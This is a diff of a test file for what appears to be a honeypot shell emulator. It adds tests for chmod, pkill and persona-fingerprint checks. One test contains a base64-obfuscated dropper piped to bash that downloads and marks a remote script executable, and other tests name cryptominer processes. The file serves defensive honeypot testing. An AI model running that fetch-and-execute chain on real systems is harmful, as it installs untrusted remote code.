@@ -16,6 +16,7 @@ from mirage.engine.router import Engine
 from mirage.engine.vfs import BaseFS, FSError, Node, SessionFS, normalize
 from mirage.models import Route, ShellContext
 from mirage.persona.loader import PersonaError, load_persona
+from mirage.persona.sanitize import find_traces
 from tests.conftest import PERSONA_DIR
 
 NOW = 1_797_000_000.0  # 2026-12-11 14:40:00 UTC
@@ -64,16 +65,18 @@ def test_persona_rejects_symlinks_in_files(tmp_path):
 
 def test_persona_rejects_unknown_owner(tmp_path):
     text = (PERSONA_DIR / "persona.yaml").read_text(encoding="utf-8")
-    text = text.replace("owner: www-data, group: www-data", "owner: nobody, group: www-data")
+    text = text.replace("owner: www-data, group: www-data", "owner: ghost, group: www-data")
     (tmp_path / "persona.yaml").write_text(text, encoding="utf-8")
     with pytest.raises(PersonaError, match="unknown owner"):
         load_persona(tmp_path)
 
 
 def test_persona_has_no_real_host_facts(persona):
-    text = (PERSONA_DIR / "persona.yaml").read_text(encoding="utf-8").lower()
-    for word in ("hyper-v", "hyperv", "wsl", "kali", "windows", "10.40.40."):
-        assert word not in text
+    # the full checklist runs in tests/test_persona_facts.py; "hypervisor" (a CPU
+    # flag every KVM guest shows) is not a trace
+    text = (PERSONA_DIR / "persona.yaml").read_text(encoding="utf-8")
+    assert find_traces(text) == []
+    assert "windows" not in text.lower()
     assert not BaseFS.from_persona(persona).nodes.get("/cdrom")  # KVM VPS story
 
 
@@ -311,7 +314,7 @@ async def test_glob_and_tilde(engine):
     sh = shell(engine)
     await run(sh, "cd /tmp && touch b.sh a.sh .hidden c.txt")
     assert (await run(sh, "echo *.sh ~ '*' nomatch*")).stdout == "a.sh b.sh /root * nomatch*\n"
-    assert (await run(sh, "echo /e*/host*")).stdout == "/etc/hostname\n"
+    assert (await run(sh, "echo /e*/host*")).stdout == "/etc/hostname /etc/hosts\n"
 
 
 async def test_m2a_pending_syntax_now_runs(engine):
@@ -326,7 +329,8 @@ async def test_m2a_pending_syntax_now_runs(engine):
 
 
 async def test_known_programs_without_implementation_are_pending(engine):
-    result = await run(shell(engine), "uname -a")
+    # top is in the persona but not modelled (uname became a handler in M2b)
+    result = await run(shell(engine), "top -bn1")
     assert (result.route, result.exit_status, result.text) == (Route.PENDING, 0, "")
 
 
@@ -433,3 +437,97 @@ async def test_exports_and_aliases_are_bounded(engine):
     assert len(sh.state.aliases) <= 128
     result = await run(sh, "alias a/b=ls")
     assert result.stderr == "-bash: alias: `a/b': invalid alias name\n"
+
+
+# --- chmod ------------------------------------------------------------------------
+
+
+@pytest.mark.parametrize(
+    ("command", "listing"),
+    [
+        ("chmod +x f", "-rwxr-xr-x"),
+        ("chmod 600 f", "-rw-------"),
+        ("chmod 4755 f", "-rwsr-xr-x"),
+        ("chmod u+s,o-r f", "-rwSr-----"),
+        ("chmod go-r f", "-rw-------"),
+        ("chmod a+w f", "-rw-rw-rw-"),
+        ("chmod +w f", "-rw-r--r--"),  # the umask (022) applies without u/g/o/a
+        ("chmod =r f", "-r--r--r--"),
+        ("chmod u=rwx,g=rx,o= f", "-rwxr-x---"),
+        ("chmod +t f", "-rw-r--r-T"),
+    ],
+)
+async def test_chmod_modes(engine, command, listing):
+    sh = shell(engine, mode="exec", user="deploy")
+    result = await run(sh, f"touch f; {command}; ls -l f")
+    assert result.stdout.startswith(listing + " 1 deploy deploy "), result.stdout
+    assert result.route == Route.VFS
+
+
+@pytest.mark.parametrize(
+    ("command", "err"),
+    [
+        ("chmod 644 /etc/hostname",
+         "chmod: changing permissions of '/etc/hostname': Operation not permitted\n"),
+        ("chmod +x nope", "chmod: cannot access 'nope': No such file or directory\n"),
+        ("chmod zz f", "chmod: invalid mode: 'zz'\nTry 'chmod --help' for more information.\n"),
+        ("chmod 755", "chmod: missing operand after '755'\n"
+                      "Try 'chmod --help' for more information.\n"),
+        ("chmod", "chmod: missing operand\nTry 'chmod --help' for more information.\n"),
+    ],
+)  # fmt: skip
+async def test_chmod_errors(engine, command, err):
+    sh = shell(engine, mode="exec", user="deploy")
+    await run(sh, "touch f")
+    result = await run(sh, command)
+    assert (result.stderr, result.exit_status) == (err, 1)
+
+
+async def test_chmod_as_root_and_verbose(engine):
+    sh = shell(engine, mode="exec")
+    result = await run(sh, "chmod -v 600 /etc/hostname")
+    assert result.stdout == (
+        "mode of '/etc/hostname' changed from 0644 (rw-r--r--) to 0600 (rw-------)\n"
+    )
+    assert (await run(sh, "chmod -f 600 /nope")).stderr == (
+        "chmod: cannot access '/nope': No such file or directory\n"
+    )
+
+
+@pytest.mark.parametrize("command", ["chmod -R 755 /tmp", "chmod g=u f", "chmod --reference=a f"])
+async def test_chmod_unmodelled_is_pending(engine, command):
+    result = await run(shell(engine, mode="exec"), command)
+    assert (result.route, result.stdout, result.stderr) == (Route.PENDING, "", "")
+
+
+async def test_bot_dropper_chain(engine):
+    """wget fails (no download), chmod finds no file, ./b.sh is not there: all logged."""
+    payload = "d2dldCBodHRwOi8vMjAzLjAuMTEzLjUvYi5zaDsgY2htb2QgK3ggYi5zaA=="
+    result = await run(shell(engine, mode="exec"), f"echo {payload} | base64 -d | bash")
+    assert result.route != Route.PENDING
+    assert "chmod: cannot access 'b.sh': No such file or directory\n" in result.stderr
+
+
+async def test_new_files_get_the_primary_group(engine):
+    sh = shell(engine, mode="exec", user="deploy")  # deploy is also in adm (gid 4)
+    listing = (await run(sh, "touch f; mkdir d; ls -ld f d")).stdout
+    assert all(" deploy deploy " in line for line in listing.splitlines())
+
+
+@pytest.mark.parametrize(
+    ("user", "command", "err", "status"),
+    [
+        ("root", "pkill nginx", "", 0),
+        ("root", "killall -9 nginx", "", 0),
+        ("root", "pkill -f 'worker process'", "", 0),
+        ("root", "pkill xmrig", "", 1),
+        ("root", "killall kdevtmpfsi", "kdevtmpfsi: no process found\n", 1),
+        ("deploy", "pkill mysqld", "pkill: killing pid 1102 failed: Operation not permitted\n", 1),
+        ("deploy", "killall -q nginx", "", 1),
+        ("deploy", "pkill '(a+)+$'", "", 1),  # never compiled as a regex
+    ],
+)
+async def test_pkill_and_killall_see_the_persona_services(engine, user, command, err, status):
+    """ps shows nginx, so pkill must find it too (docs/fingerprint.md)."""
+    result = await run(shell(engine, mode="exec", user=user), command)
+    assert (result.stderr, result.exit_status) == (err, status)
